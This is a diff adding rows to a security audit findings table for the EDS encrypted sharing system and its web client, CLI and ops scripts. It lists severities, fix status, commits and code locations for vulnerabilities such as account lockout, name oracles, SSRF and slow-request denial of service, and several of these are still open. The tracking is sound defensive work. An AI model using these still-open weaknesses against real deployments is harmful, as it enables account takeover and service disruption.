+| AVAIL-6 | Low | Fixed (703ce1c1) | Backend | - | No limit on the number of entries in `secrets` (10,000 accepted, duplicates accepted) | eds-core/.../managers/ProcessTrusteeManager.java (PUT /circles/{id}/secrets), ProcessTrusteeRequest |
+| DATA-1 | High | Fixed (4b9cc97a) | Backend | - | A stale CircleEntity is written back after the row lock: a rotation racing a rename, a rotate request or a Trustee removal destroys the Circle's external key | ProcessCircleManager.updateCircle/rotateCircle, ProcessTrusteeManager.removeTrustee, CommonDao.lockCircle |
+| DATA-2 | Low | Fixed (b4007a18, 00ae132a) | Backend | - | A Circle can be left without any Administrator (the last Administrator may remove or demote themselves) | ProcessTrusteeManager.removeTrustee/alterTrustee, ProcessMemberManager delete/invalidate |
+| DATA-4 | Low | Partly (b4007a18, 4afcf2c6); rest: BLACKBOX4-4 | Backend | Fix if cheap | Concurrent change of one object ends in a 500 (deadlock, stale row or foreign key violation) instead of a clean refusal | ProcessDataManager.moveData, CommonDao.refusal, UploadDataManager |
+| DATA-5 | Info | Open | Backend | Fix if cheap | Integer identities (eds_sessions.id and all others) are 32 bit | eds-core/src/main/resources/META-INF/eds-schema.sql (INTEGER GENERATED BY DEFAULT AS IDENTITY) |
+| DATA-7 | Low | Fixed (0ad136d8) | Backend | - | A download prepared just before a rotation of the Circle Secret ends answers 500 with an error id instead of succeeding | stream/ContentStreamer.java, services/DataService.java (content, streamOf) |
+| AUTH-1 | Medium | Fixed (703ce1c1, 55baa707, 73c6fde5) | Backend | - | Brute-force lock is off by default (eds.auth.max.failed.attempts = 0) | eds-core/.../enums/StandardSetting.java (eds.auth.delay.*), managers/LoginDelay.java |
+| AUTH-2 | Medium | Open (parked fix) | Backend | Owner decision | With the lock enabled, anyone can lock out any account, including the System Administrator | eds-core/.../model/CommonDao.java:beginAttempt, managers/AuthAttempts.java |
+| AUTH-3 | Medium | Open | Backend | Fix if cheap | Unauthenticated oracle for account names, pending invitations and Circle membership (a request with a circleId answers before the passphrase is checked) | eds-core/.../managers/AuthAttempts.java:findAccount, CommonDao.findMemberByNameAndCircleId |
+| AUTH-4 | Medium | Open | Backend | Owner decision | A Session alone suffices for operations which create durable access or destroy data (createMember ADMIN, invite, alterMember, settings, Circle delete, rotation) | ProcessMemberManager.requirePassphraseFor, ProcessCircleManager.deleteCircle, SettingManager |
+| AUTH-5 | Medium | Fixed (b4007a18) | Backend | - | An invitation can be accepted by many parallel requests; the last writer wins the account | ProcessMemberManager.processInvitation |
+| AUTH-6 | Medium | Accepted (small groups: hostile demoted Circle Administrator needed; invitations expire) | Backend | Accept | A pending invitation outlives the rights of the one who issued it | ProcessMemberManager.inviteMember / processInvitation, InvitationEntity |
+| AUTH-7 / AUTH-9 / BLACKBOX4-8 | Medium | Open (parked fix) | Backend | Owner decision | Any Member can mint accounts without the System Administrator (open registration), including accepting their own invitation | ProcessMemberManager.inviteMember, ProcessCircleManager.perform, processInvitation |
+| AUTH-8 | Medium | Partly (b4007a18); rest: see details | Backend | Accept | Dummy PBKDF2 for an unknown name uses the current iteration setting, not the account's: timing oracle for names after a change of eds.crypto.pbe.iterations | AbstractManager.spendThePassphraseCost, CommonDao.findMemberOfHighestPasswordCost |
+| ACCESS-1 | Medium | Open | Backend | Owner decision | Any ADMIN-role account (not only the first) can delete any Circle and any Member and change all settings; the Circle delete rule contradicts its Javadoc | ProcessCircleManager.hasAdminRights/deleteCircle, SettingManager, deleteMember |
+| ACCESS-2 | Medium | Accepted (small groups: hostile Circle Administrator needed; the Member can leave) | Backend | Accept | A Circle administrator can force any existing Member into a Circle without consent and chooses that Member's Circle secret | ProcessMemberManager.inviteMember -> addToCircle |
+| ACCESS-3 | Low | Accepted (small groups: Members know each other; only Members see the list) | Backend | Accept | Every Member sees every account, including pending invitations, the first administrator and who must still change the passphrase | eds-core/.../managers/FetchMemberManager.java:perform (list branch) |
+| ACCESS-4 | Low | Fixed (04298471, 1d088f34, 69da6e0b) | Backend | - | A fresh stone is claimed by the first request that carries credentials, and that account becomes the System Administrator | AbstractManager.claimStone, MasterKeyManager.checkPermitted |
+| ACCESS-5 | Low | Fixed (b4007a18) | Backend | - | A Member can inject "files changed" notifications into any Circle whose id he knows | eds-core/.../ShareBean.java circlesOf / processData |
+| CRYPTO-1 | Medium | Partly (1ef326e3, 443e12de); rest: AUTHZ4-5 | Backend | Fix if cheap | The "128 bit" entropy estimator accepts natural-language and keyboard-pattern passphrases (and MasterKey secrets) of 20-45 bits | eds-core/.../jce/EntropyVerifier.java (passphrase floor), Tolk's port |
+| CRYPTO-2 | Medium | Partly (04298471, 5e5a8106, 6a6373b8, 69da6e0b); rest: BLACKBOX4-3 | Backend | Accept | POST /masterKey reads its source URL before any passphrase check while the stone is locked or unclaimed: blind SSRF, timing oracle, block of the unlock path | MasterKeyManager.perform/readSecretWhileLocked/checkPermitted, jce/MasterKey source readers |
+| CRYPTO-3 | Medium | Partly (17d1e24e); rest: AUTHZ4-5 | Backend | Fix if cheap | The MasterKey is not stretched and its key check value sits in the database: offline guess oracle for a weak MasterKey source | eds-core/.../jce/MasterKey.java (derive, stretch, kcv), MasterKeyManager setup |
+| CRYPTO-4 | Low | Fixed (1a6f9dea, 505c7823) | Backend | - | The sealed author of a feature entry is not bound to the entry | managers/EntrySeals.java sealAuthor/tryOpenAuthor |
+| CRYPTO-5 | Low | Fixed (b6fbd159, 17d1e24e, 4886af52, 69da6e0b) | Backend | - | One MasterKey wrap key with random 96-bit nonces for everything, and no way to rotate the MasterKey | jce/Crypto.sealWithMasterKey, jce/MasterKey, MasterKeyManager/MasterKeyRotation* |
+| CRYPTO-6 | Info | Partly (69da6e0b); rest: see details | Backend | Fix if cheap | Secrets are not wiped from the heap | jce/Crypto.java derivePasswordKey (PBEKeySpec), jce/MasterKey, RotationBean |
+| CRYPTO-7 | Info | Open | Backend | Owner decision | Key derivation details deviate from common practice | jce/Crypto.generateSecretChars, KeyAlgorithm.PBE_GCM_256, MasterKey.peersKey, StatusManager.checksum |
+| CRYPTO-8 | Info | By design | Backend | Accept | What the database shows without the MasterKey: names and exact sizes in clear | eds-core/src/main/resources/META-INF/eds-schema.sql (eds_metadata.name, sizes) |
+| CRYPTO-9 | Info | Partly (69da6e0b); rest: see details | Backend | Accept | Download token is a bearer secret in the URL query, valid 60 minutes by default | managers/MediaManager.java downloadToken/openDownloadToken, services/DataService (content?token) |
+| INPUT-1 | Medium | Partly (b4007a18, 1d4bc290, c03b7113); rest: AUTHZ4-7, AUTHZ4-3, BLACKBOX4-6 | Backend | Owner decision | Names are not validated or normalised (look-alikes, zero-width, bidi, NBSP, NUL, empty); Circle, object and entry names accept control and bidi characters | eds-api/.../requests/AbstractRequest.java name checks, CaseFolding, ProcessMemberManager |
+| INPUT-2 | Low | Fixed (703ce1c1) | Backend | - | Settings are not validated: session and invitation values break every login or make Sessions endless; PBKDF2 iterations may be 1000 to 999,999,999 | managers/SettingManager.java checkAllowedValues |
+| INPUT-3 | Low | Partly (703ce1c1, 6a6373b8, 4afcf2c6); rest: HTTP4-7 | Backend | Fix if cheap | Unhandled errors return raw exception text (SQL statement, NullPointerException message); a null pageSize gives a 500 | services/CommonService.java runRequest, FailureMapper |
+| INPUT-4 | Low | Open | Backend | Owner decision | Circle names are an existence oracle across the stone | eds-core/.../managers/ProcessCircleManager.java (name conflict on create and rename) |
+| INPUT-5 | Low | Fixed (703ce1c1, ef6b0461) | Backend | - | API (JSON) responses carry no Cache-Control or X-Content-Type-Options; only the PWA paths and the content endpoint get security headers | ApiHeaders filter, eds-quarkus/src/main/resources/application.properties |
+| INPUT-6 | Low | Partly (b4007a18); rest: AUTHZ4-3 | Backend | Fix if cheap | A Member's `publicKey` is stored unvalidated | ProcessMemberManager setMemberKey, Constants.PUBLIC_KEY_PATTERN |
+| INPUT-7 | Low | Partly (b4007a18, 5d3f5cd1); rest: BLACKBOX4-7 | Backend | Owner decision | Documented rule "the new account name is not `admin`" is not implemented | ProcessMemberManager.updateOwnAccountName, RESERVED_ACCOUNT_NAME |
+| INPUT-8 | Info | By design | Backend | Accept | Display names can copy another Member's name | ProcessMemberManager.applyDisplayName, AbstractRequest.checkValidDisplayName |
+| INPUT-9 | Info | Fixed (b4007a18) | Backend | - | Adding a pending-invitation account as Trustee (or Circle administrator) ends in HTTP 500 with an internal message | ProcessTrusteeManager.addTrustee, ProcessCircleManager create |
+| INPUT-10 / R2-HTTP-9 | Info | Open | Backend | Owner decision | Unauthenticated disclosure of version, database engine, persistence and storage ceiling; full OpenAPI document exposed | POST /api/v1/version (VersionService), GET /api/v1/openapi.json |
+| INPUT-11 | Info | Fixed (703ce1c1) | Backend | - | Default eds.cors.value is http://localhost | eds-core/.../enums/StandardSetting.java (CORS) |
+| INPUT-12 | Info | Open | Backend | Fix if cheap | Assorted API behaviour which differs from the documentation | MemberService invalidate, ProcessMemberManager, entry update, OpenAPI texts |
+| PEER-1 | Medium | Fixed (ac85980a, 040bcccc) | Backend | - | Sealed-message assembly on the peers channel is O(n) per piece and unbounded across senders: any database user can stall the channel of all stones | eds-core/.../peers/Peers.java assemble, PartialStore, PostgresPeers.hear |
+| PEER-2 | Medium | Partly (2656fff0); rest: DATA4-6 | Backend | Fix if cheap | A database user can hold the advisory locks of the claims and so stop all rotations (and the sanity check) on all stones | peers/PostgresClaims.java, rotation/CircleRotations.java, peers/ClaimWatch.java |
+| WEB-1 | Medium | Open | Rune | Fix if cheap | Decrypted staged files and paused downloads are not removed when the session ends by itself (expiry, 401, closed tab), only at an explicit logout | eds-quarkus/src/main/webui/src/session.ts sessionEnded, downloads.ts |
+| WEB-2 | Low | Accepted (small groups: hostile Member needed) | Rune | Accept | Calendar export and re-export pass a peer's unknown iCalendar lines through unchanged (ATTACH, URL, VALARM with ACTION) | eds-quarkus/src/main/webui/src/features/calendar.ts (parseEvent, export) |
+| WEB-3 | Low | Open | Rune | Accept | Session token (and the status keys of other stones) in web storage, readable by any script of the origin | eds-quarkus/src/main/webui/src/session.ts (sessionStorage eds.session) |
+| WEB-4 / R2-HTTP-10 | Low | Open | Rune | Owner decision | CSP allows `connect-src https:` and has no Trusted Types or COOP, so a future XSS could exfiltrate everything | eds-quarkus/src/main/resources/application.properties (CSP header) |
+| WEB-5 | Info | Fixed (90aad708) | Rune | - | `acc` of a location entry is not validated as a number | eds-quarkus/src/main/webui/src/features/location.ts isPosition |
+| CLI-1 | Medium | Fixed (002936da) | Tolk | - | Tolk shows remote text unsanitised: terminal escape injection in non-interactive output, OSC 8 hyperlinks and SGR styling in the TUI | eds-cli/internal/commands/env.go say/note/fail, tui panes |
+| CLI-2 | Medium | Partly (002936da, 07b4599e); rest: T2-1 | Tolk | Owner decision | Plain `http://` stone URLs to any host are accepted silently; the passphrase then crosses the network in clear | eds-cli/internal/commands/stones.go normaliseURL, secureurl, agent |
+| CLI-3 | Low | Fixed (002936da, 07b4599e) | Tolk | - | The file name chosen by the server is the local file name; no control, Windows or special-name filtering | eds-cli/internal/safefile (Name, isReserved), service/rune.go |
+| CLI-4 | Low | Fixed (002936da) | Tolk | - | Invitation link (token and chamber secret) is taken as a command-line argument | eds-cli/internal/commands/account.go (tolk accept) |
+| CLI-5 | Low | Partly (002936da); rest: AUTHZ4-6 | Tolk | Accept | Container passphrase has no strength rule, and TOLK_KDF_ITERATIONS lowers the KDF cost in the release binary | eds-cli/internal/commands/container.go, Tolk's estimator port |
+| CLI-6 | Info | Partly (002936da); rest: see details | Tolk | Accept | Tolk agent has no peer check; same-user processes get sessions and E2E account keys | eds-cli/internal/agent/agent.go, socket.go |
+| CLI-7 | Info | Fixed (002936da) | Tolk | - | Downloads in Tolk are unbounded and follow the server blindly (disk fill, symlink through partial-file side files) | eds-cli/internal/client/client.go, commands/transfer.go, safefile |
+| OPS-1 | Low | Fixed (703ce1c1) | Backend | - | Plain HTTP stays enabled by default even when a TLS certificate is configured; no HSTS; redirect mode follows the Host header | eds-quarkus/.../SecureTransport.java, application.properties |
+| OPS-2 | Low | Accepted (small groups: operations, parked) | Ops | Accept | eds.sh and container-store.sh do not check the ownership or mode of what they use in /tmp | accessories/podman/container-store.sh, eds.sh |
+| OPS-3 | Low | Accepted (small groups: operations, parked) | Ops | Accept | eds.sh creates the logs directory and log files readable by other users; eds.env mode is neither set nor checked | eds.sh (logs directory), accessories/podman/logs |
+| OPS-4 | Low | Accepted (small groups: operations, parked) | Ops | Accept | Container hardening is minimal (default capabilities, writable root file system, writable jar, unpinned base image, no process-level flags) | accessories/podman/Containerfile |
+| OPS-5 / R2-OPS-8 | Low | Accepted (small groups: build tooling only) | Ops | Accept | Supply chain gaps: no Go vulnerability scan, no Maven wrapper checksum, unverified Node download, CI actions not pinned | .github/workflows/build.yml, eds-cli/go.mod, mvnw |
+| OPS-6 | Low | Accepted (small groups: operations, parked) | Backend | Accept | Failed logins, locks and busy answers leave no audit trail | services/CommonService.runRequest, managers/AuthAttempts.java, LoginDelay.java |
+| OPS-7 | Info | Open | Docs | Fix if cheap | Documentation versus reality | RUNNING.md |
+| R2-AUTHZ-1 | High | Fixed (55baa707) | Backend | - | The login delay lets anyone lock any account out, also the Stone Administrator, on the default configuration | eds-core/.../managers/LoginDelay.java (admit); AbstractManager.java (admit, checkPassphrase) |
+| R2-AUTHZ-2 | Medium | Fixed (8cc7b67c) | Backend | - | A Stone Administrator who makes an account can keep its account recovery code, which outlives the Member's own passphrase change and later takes the account | eds-core/.../managers/ProcessMemberManager.java (firstChoice); AbstractManager.java (passphrase change keeps wrapper) |
+| R2-AUTHZ-3 | Medium | Fixed (4c144cec) | Backend | - | POST /masterKey/rotation accepts any account with the ADMIN role, and a Session, not only the first Stone Administrator with a passphrase | eds-core/.../managers/MasterKeyRotationManager.java (perform, verifyRequest MASTER_KEY) |
+| R2-AUTHZ-4 | Low | Fixed (00ae132a) | Backend | - | Two Circle Administrators who demote each other at the same moment leave the Circle without an Administrator | eds-core/.../managers/ProcessTrusteeManager.java (alterTrustee, refuseLastAdministrator) |
+| R2-AUTHZ-5 | Low | Fixed (1d088f34) | Backend | - | EDS_TEST_STONE=true opens the claim of a PostgreSQL stone (no claim code), although RUNNING.md says the flag is ignored when EDS_DB_URL is set | eds-quarkus/.../DatabaseStartup.java; eds-core/.../managers/ClaimCode.java (isTestStone) |
+| R2-AUTHZ-6 / R2-CRYPTO-5 | Low | Fixed (6a6373b8) | Backend | - | An anonymous request with the Stone Administrator's name unlocks a locked stone until its passphrase check fails, and other requests are served meanwhile | eds-core/.../managers/MasterKeyManager.java (readLockedSource, processLocked: install before authenticate) |
+| R2-AUTHZ-7 | Low | Partly (1d4bc290); rest: AUTHZ4-7 | Backend | Fix if cheap | Account names with no-break spaces are accepted, so a look-alike of any account can be made (INPUT-1 fix incomplete) | eds-api/.../requests/AbstractRequest.java (checkName, normalisedName, isForbiddenInName) |
+| R2-CRYPTO-1 | High | Fixed (4886af52) | Backend | - | The MasterKey replacement job seals tampered, inserted or deleted settings anew and renews their manifest | eds-core/.../managers/MasterKeyRotationManager.java (rewrap SETTINGS, seal, renewManifest); SettingEntity.java |
+| R2-CRYPTO-2 | Medium | Fixed (4886af52) | Backend | - | A retired MasterKey version comes back when the database says it is not retired: forged seals of the leaked old key verify again, and the job launders them | eds-core/.../entities/MasterKeyEntity.java (state unsealed); MasterKeyManager.java (loadStored, loadOthers) |
+| R2-CRYPTO-3 / R2-DATA-2 | Medium | Fixed (505c7823) | Backend | - | Row seals bind other rows by internal id, but Member and Circle seals do not cover their own id: swapping row contents moves trust levels | eds-core/.../entities/MemberEntity.java, CircleEntity.java, TrusteeEntity.java (sealFields) |
+| R2-CRYPTO-4 | Medium | Fixed (6a6373b8, 54f7af37) | Backend | - | The MasterKey source URL given in a MasterKey request is stored in clear in the database and shown to every administrator | eds-core/.../managers/MasterKeyManager.java (updateMasterKeySetting); SettingManager.convert |
+| R2-CRYPTO-6 | Low | Fixed (6a6373b8) | Backend | - | The check for public addresses of a claimed source misses NAT64, 6to4, IPv4-compatible and reserved ranges | eds-core/.../jce/MasterKey.java (isPublic) |
+| R2-CRYPTO-7 / R2-DATA-11 | Low | Fixed (4886af52) | Backend | - | A client-supplied sealed value or a peers message naming a known but unloaded MasterKey version locks the stone | eds-core/.../jce/MasterKey.java (unavailable); MediaManager.java (download token); peers/Peers.java |
+| R2-CRYPTO-8 | Info | Fixed (6a6373b8) | Backend | - | Raw JCE exception text reaches the client ('Tag mismatch') | eds-core/.../jce/Crypto.java (new CryptoException(e.getMessage())), HybridKem.java |
+| R2-CRYPTO-9 | Info | Fixed (4886af52) | Backend | - | The manifest of the settings is compared with String.equals | eds-core/.../model/SettingsSeal.java |
+| R2-CRYPTO-10 | Info | Fixed (4886af52) | Backend | - | After the take-over the raw secret of the current MasterKey stays in memory for the life of the stone | eds-core/.../jce/MasterKey.java (nextSecret kept after flip) |
+| R2-HTTP-1 | High | Fixed (974b6000, 996f91e0) | Backend | - | One Member takes every database connection with slow content uploads, and the whole stone stops answering | eds-core/.../services/DataService.java (uploadContent, putThumbnail); ShareBean.java (StreamTransaction) |
+| R2-HTTP-2 | Medium | Partly (974b6000); rest: HTTP4-4 | Backend | Fix if cheap | Slow-reading downloads still lock every other download out of the stone (AVAIL-1 fix bypassable) | eds-core/.../stream/ContentStreamer.java, WriteDeadline.java, StreamLimit.java |
+| R2-HTTP-3 | Medium | Fixed (6a6373b8) | Backend | - | A locked stone can be pinned by anonymous MasterKey requests (unbounded 600,000-iteration stretch, worker threads held 10 s) | eds-core/.../managers/MasterKeyManager.java (processLocked derive, readSecretWhileLocked waitOutTheFailure) |
+| R2-HTTP-4 | Low | Fixed (6a6373b8) | Backend | - | A locked stone tells anonymous clients the Stone Administrator's account name | eds-core/.../managers/MasterKeyManager.java (checkPermitted) |
+| R2-HTTP-5 / R2-RUNE-3 | Low | Fixed (ef6b0461, 689ffe17) | Backend | - | API security headers (no-store, nosniff, CSP, X-Frame-Options) are skipped for non-normalised paths and for any request with an Upgrade header | eds-quarkus/.../ApiHeaders.java (raw path startsWith /api/v1/, any Upgrade) |
+| R2-HTTP-6 | Low | Partly (5c45a011); rest: see details | Backend | Fix if cheap | Many sources holding one pre-AUTH WebSocket place each keep every real user out of the live channel | eds-core/.../socket/PreAuthSlots.java (eviction rule); SocketHub.java |
+| R2-HTTP-7 | Low | Open | Backend | Owner decision | Readiness says 'EDS is ready' while the stone is locked | eds-core/.../EDSHealthCheck.java (settings.isReady only); RUNNING.md readiness |
+| R2-HTTP-8 | Info | Fixed (3f19adff, 996f91e0) | Backend | - | A JSON body without length over HTTP/2 is read to its end after it was refused | eds-quarkus/.../BodyLimit.java; eds-core/.../services/BodyCounter.java |
+| R2-DATA-1 | Medium | Fixed (4886af52) | Backend | - | Any steady writer keeps the MasterKey replacement from ever finishing | eds-core/.../rotation/MasterKeyRotationJob.java (sealWith); jce/MasterKey.java (writeVersion) |
+| R2-DATA-3 | Medium | Fixed (505c7823) | Backend | - | The Stone Administrator is 'the lowest id', which is not sealed: a second ADMIN takes over | eds-core/.../managers/AbstractManager.java (stoneAdministrator); CommonDao.java (findFirstMember) |
+| R2-DATA-4 | Medium | Fixed (505c7823) | Backend | - | Entry content moves between entries; ownership follows the row and authors vanish silently | EntryEntity seal (metadata_id only); eds_metadata/eds_data unsealed; FeatureManager (author null) |
+| R2-DATA-5 | Medium | Fixed (00ae132a) | Backend | - | The storage ceiling is checked before the write, without a lock: parallel uploads overshoot it many times | eds-core/.../managers/StorageCeiling.java; UploadDataManager.java; ProcessDataManager.java |
+| R2-DATA-6 | Medium | Fixed (00ae132a) | Backend | - | A Member removed from a Circle still writes into it for as long as an upload streams | ShareBean.uploadContent / UploadDataManager.perform (authorized once); processData copy/move |
+| R2-DATA-7 | Low | Fixed (00ae132a, d106c886) | Backend | - | Authorization is checked before the Circle lock and not again after it | eds-core/.../managers/ProcessTrusteeManager.java (addTrustee, alterTrustee, removeOrLeave); FeatureManager lockCircle |
+| R2-DATA-8 | Low | Accepted | Backend | Accept | One row which fails (seal or AAD) stops the MasterKey replacement for good | eds-core/.../managers/MasterKeyRotationManager.java (rewrap, stale) |
+| R2-DATA-9 | Low | Fixed (040bcccc) | Backend | - | The peers' incomplete-message store can be filled under the id of a stone which has been heard | eds-core/.../peers/Peers.java (received), PartialStore.java (begin, add) |
+| R2-DATA-10 | Low | Fixed (4886af52) | Backend | - | A stone that misses the take-over for longer than the grace can write rows of a retired version | MasterKeyRotationBean GRACE_MILLIS vs MasterKeyRotationRunner watch; MasterKeyRotationManager.retire |
+| R2-DATA-12 | Info | Open | Backend | Fix if cheap | EDS_RESEAL_ON_START reseals at every start while it is set | eds-core/.../ManagementBean.java (loadMasterKey); model/RowResealer.java (requested) |
+| R2-RUNE-1 | Medium | Fixed (c9d08bc1, 8cc7b67c) | Rune | - | The account recovery code which the stone issues in Rune's own flows is thrown away, survives passphrase changes, and Rune says 'nobody can recover it' | eds-quarkus/.../webui/src/session.ts (login), account.ts (acceptInvitation, changePassphrase); accept.ts |
+| R2-RUNE-2 | Low | Fixed (c9d08bc1) | Rune | - | Rune derives its API address from the page path, so Rune opened at //index.html talks to the host 'api' | eds-quarkus/src/main/webui/src/backend.ts (BASE_PATH); invitation.ts |
+| R2-RUNE-4 | Low | Fixed (ef6b0461) | Rune | - | A 404 under /assets/ is cached as public, immutable, max-age=31536000 | eds-quarkus/src/main/resources/application.properties (filter on /assets/.*) |
+| R2-RUNE-5 | Low | Fixed (c9d08bc1, 90aad708) | Rune | - | An avatar id 'constructor', which the stone's pattern allows, is looked up on plain objects and throws in Rune's popups | eds-quarkus/.../webui/src/avatar-pictures.ts, avatars.ts; components/pane-popup.ts |
+| R2-RUNE-6 | Low | Fixed (c9d08bc1) | Rune | - | Decrypted chamber names and entries are shown without the stone's name rules (bidi and other format characters) | eds-quarkus/.../webui/src/e2e/names.ts (revealName); components/files.ts, preview.ts, downloads.ts |
+| R2-RUNE-7 | Low | Fixed (c9d08bc1, e2b0a6e5) | Rune | - | An invitation link stays in the browser history until it is accepted, and opening one replaces the logged-in session | eds-quarkus/.../webui/src/main.ts (hashchange); components/accept.ts; invitation.ts |
+| R2-OPS-1 | Medium | Fixed (c03bbeb2, 37944d0a, ef28b7c4) | Ops | - | The trusted-proxy setting that RUNNING.md gives never matches in the container deployment, so all clients become one source and one client can block every login | RUNNING.md (EDS_TRUSTED_PROXIES); accessories/podman/stone (help proxy, settings template); eds.sh |
+| R2-OPS-2 | Medium | Partly (f4b07f46); rest: OPS4-5 | Ops | Accept | eds.sh fitnesse start runs FitNesse on every interface without authentication, which allows remote command execution as the developer | eds.sh (fitnesse start: java -jar fitnesse-standalone.jar -p); RUNNING.md FitNesse section |
+| R2-OPS-3 | Low | Fixed (9d98cab1) | Ops | - | stone masterkey load can't claim a fresh stone (it sends no claim code), and stone start never shows the code, but RUNNING.md tells operators to claim with it | accessories/podman/stone (loadMasterKey, doStart, env pass-on); RUNNING.md |
+| R2-OPS-4 | Low | Fixed (c9d08bc1, 9d98cab1) | Tolk | - | Tolk, eds.sh and the stone script throw away the account recovery code that the stone shows only once | eds-cli/internal/client/api.go (ProcessMemberResponse); commands/stones.go, account.go; eds.sh; podman/stone |
+| R2-OPS-5 | Low | Fixed (c9d08bc1) | Tolk | - | The claim code is taken from a command-line flag, where every local user can read it, and the docs recommend that flag | eds-cli/internal/commands/stones.go (--claim-code); eds.sh hints; RUNNING.md |
+| R2-OPS-6 | Low | Fixed (c9d08bc1, 07b4599e) | Tolk | - | EDS_CLAIM_CODE in the environment is sent with every login to every stone | eds-cli/internal/client/client.go (New sets ClaimCode from env), api.go (LoginAs); agent.go |
+| R2-OPS-7 | Low | Fixed (07b4599e) | Tolk | - | TOLK_ALLOW_HTTP=true 'for a run' stays on for the agent's lifetime, and the agent goes on sending the passphrase over plain HTTP | eds-cli/internal/secureurl/secureurl.go (envAllows); agent/spawn.go; agent.go (session) |
+| R2-OPS-9 | Low | Fixed (9d98cab1) | Ops | - | The documented MasterKey replacement doesn't fit the scripts: generate refuses the new source or, with --force, destroys the current one; next source not passed | RUNNING.md (Replacing the MasterKey); eds.sh and accessories/podman/stone (masterkey generate, start) |
+| R2-OPS-10 | Low | Fixed (ec10b3fb, 7e272146) | Backend | - | The stone reads a MasterKey file that other users can read, without a word | eds-core/.../jce/MasterKey.java (readFile checks only isRegularFile) |
+| R2-OPS-11 | Info | Partly (9d98cab1, c9d08bc1, 9a5abdd2); rest: see details | Docs | Fix if cheap | The docs and texts disagree with the code on the claim code, the database and the MasterKey | eds-core/.../managers/ClaimCode.java (banner); podman/stone (template); RUNNING.md; release/README.txt; Tolk account.go |
+| R2-OPS-12 | Info | Fixed (07b4599e) | Tolk | - | *.localhost host names count as loopback, so plain http to them is allowed without --insecure-http | eds-cli/internal/secureurl/secureurl.go (Loopback suffix .localhost) |
+| R2-OPS-13 | Info | Fixed (07b4599e) | Tolk | - | Windows reserves COM¹/LPT¹ and the like, which safefile.Name lets through | eds-cli/internal/safefile/safefile.go (isReserved) |
+| R2-BLACKBOX-1 | Medium | Fixed (6a6373b8) | Backend | - | SSRF and local-file oracle via POST /api/v1/masterKey url on an unlocked stone | eds-core/.../managers/MasterKeyManager.java (readRawSecret, one-argument readMasterKeySecretFromUrl); jce/MasterKey.java |
+| R2-BLACKBOX-2 | Low | Fixed (6a6373b8) | Backend | - | file: MasterKey source gives the claimer a local-file existence/entropy oracle | eds-core/.../managers/MasterKeyManager.java (claim path); jce/MasterKey.java (file: read unconditionally) |
+| AUTHZ3-1 | Medium | Fixed (d106c886) | Backend | - | A Circle Administrator demoted while its delete waits for the Circle lock still deletes the Circle | eds-core/.../managers/ProcessCircleManager.java (deleteCircle, stillAdministrator) |
+| AUTHZ3-2 / BLACKBOX3-2 | Low | Partly (c03b7113, 469d6148); rest: AUTHZ4-7, BLACKBOX4-6 | Backend | Fix if cheap | Account names with invisible combining marks and variation selectors are accepted: pixel-identical look-alikes of any account (AUTHZ-7 fix incomplete) | eds-api/.../requests/AbstractRequest.java (isPlainAccountName, isForbiddenInName) |
+| AUTHZ3-3 | Low | Fixed (73c6fde5) | Backend | - | The login delay is reset by filling its table with junk names, which the passphrase place refuses as busy after they took an entry | eds-core/.../managers/LoginDelay.java (admit, makeRoom); AbstractManager.java |
+| AUTHZ3-4 | Low | Fixed (d106c886) | Backend | - | A Trustee demoted to READ keeps writing: they replace the content of their own calendar events (and any author entry) at full size | eds-core/.../managers/FeatureManager.java (changeEntry, allowed) |
+| AUTHZ3-5 | Info | Fixed (69da6e0b) | Backend | - | A stone claimed through any request other than the login gives its Stone Administrator no account recovery code | eds-core/.../managers/AbstractManager.java (claimStone); ProcessMemberManager.java; MasterKeyManager.java |
+| AUTHZ3-6 | Info | Fixed (5d3f5cd1) | Backend | - | PLAN.md says no account name is reserved; the code still refuses admin at a rename but lets create, invitation and claim take it | eds-core/.../managers/ProcessMemberManager.java (RESERVED_ACCOUNT_NAME); accessories/design/PLAN.md |
+| AUTHZ3-7 | Info | Fixed (1f798093) | Backend | - | The MasterKey request compares the Stone Administrator's name with equalsIgnoreCase, every other place with CaseFolding | eds-core/.../managers/MasterKeyManager.java (adminName compare) |
+| CRYPTO3-1 | Low | Fixed (69da6e0b) | Backend | - | A database writer retires the NEXT MasterKey version while in use: replacement ends silently, rows sealed with it fail, stone stays ready | eds-core/.../managers/MasterKeyManager.java (refreshVersions); jce/MasterKey.java (retire); rotation/MasterKeyRotationJob.java |
+| CRYPTO3-2 | Low | Fixed (69da6e0b) | Backend | - | A download token holds the object key under the MasterKey: a logged token URL, the MasterKey and a database copy decrypt the object for good | eds-core/.../managers/MediaManager.java (token); webui/src/media.ts; SECURITY.md |
+| CRYPTO3-3 / BLACKBOX3-1 | Low | Fixed (69da6e0b) | Backend | - | A next source which is a retired (leaked) MasterKey is accepted: a replacement can go back to the leaked secret | eds-core/.../managers/MasterKeyManager.java (acceptNext); MasterKeyRotationManager.java |
+| CRYPTO3-4 | Info | Fixed (69da6e0b) | Backend | - | Copies of the raw MasterKey source are left on the heap by the locked and unlocked MasterKey request | eds-core/.../managers/MasterKeyManager.java (readSecretWhileLocked, unlockWith, processUnlocked, confirmSource) |
+| HTTP3-1 | High | Fixed (996f91e0, 47019591) | Backend | - | Anonymous slow request bodies hold every worker thread, and the whole REST API stops answering | eds-quarkus/.../BodyLimit.java; eds-core/.../services/DataService.java (putThumbnail); accessories/podman/stone (nginx) |
+| HTTP3-2 | Medium | Partly (3e24b752); rest: HTTP4-4 | Backend | Fix if cheap | Three Members keep every stream place with downloads they never read, renewed each minute | eds-core/.../stream/StreamLimit.java, ContentStreamer.java, RateFloor.java; DataService.java |
+| HTTP3-3 / OPS3-1 | Medium | Fixed (ef28b7c4) | Backend | - | With EDS_TRUSTED_PROXIES=local every local user of the host chooses its source, and can lock a remote user out of their account | eds-core/.../source/TrustedProxies.java; accessories/podman/stone (doInit); SECURITY.md |
+| HTTP3-4 | Info | Partly (67a1c5f3); rest: HTTP4-7 | Backend | Fix if cheap | The login and every other passphrase request don't tell in the contract that they answer 503 SERVICE_BUSY | eds-core/.../services/openapi/ReturnCodeCauses.java, OperationDocumenter.java; openapi.json |
+| HTTP3-5 | Info | Fixed (996f91e0) | Backend | - | An HTTP/2 body without length to an endpoint which reads no body is received to its end (up to 1100 MB) | eds-quarkus/.../BodyLimit.java; eds-core/.../services/BodyCounter.java |
+| DATA3-1 | Low | Partly (d106c886); rest: DATA4-1 | Backend | Fix if cheap | An upload deadlocks with the deletion of its Circle; on H2 an upload makes the deletion fail | eds-core/.../managers/UploadDataManager.java; AbstractManager.java (confirmTrustee); ProcessCircleManager.java (deleteCircle) |
